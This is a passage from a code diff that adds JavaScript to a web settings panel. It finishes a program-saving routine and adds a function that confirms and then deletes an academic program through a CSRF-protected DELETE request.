+            programEditId = null;
+            addLog(`Updated program "${name}"`);
+            showToast('Program saved.', 'success');
+            await loadSettingsData(true);
+            renderSettingsContent();
+        } else {
+            showToast(data.error || 'Could not save program.', 'error');
+        }
+    } catch (e) { showToast('Network error. Please try again.', 'error'); }
+    finally { programSavingId = null; }
+}
+
+async function deleteProgram(id){
+    const program = (settingsData.programs || []).find(p => String(p.id) === String(id));
+    if (!program) return;
+    const confirmed = await showConfirmModal({
+        title: 'Delete this program?',
+        message: `"${escapeHtml(program.name)}" will be removed from ${escapeHtml(program.faculty_name || 'this faculty')}.`,
+        confirmLabel: 'Delete Program',
+    });
+    if (!confirmed) return;
+    try {
+        const res = await fetch(SETTINGS_API, {
+            method: 'DELETE',
+            headers: {'Content-Type':'application/json'},
+            body: JSON.stringify({csrf_token: CSRF_TOKEN, type:'program', id: Number(program.id)})
+        });
+        const data = await res.json();
+        if (res.ok && data.success) {
+            if (programEditId === String(program.id)) programEditId = null;
+            addLog(`Deleted program "${escapeHtml(program.name)}"`);
+            showToast('Program deleted.', 'success');
+            await loadSettingsData(true);
+            renderSettingsContent();
+        } else {
+            showToast(data.error || 'Could not delete program.', 'error');
+        }
+    } catch (e) { showToast('Network error. Please try again.', 'error'); }
 }
 
 // ---------- Logos (SSG site-wide + per-department DSG) ----------
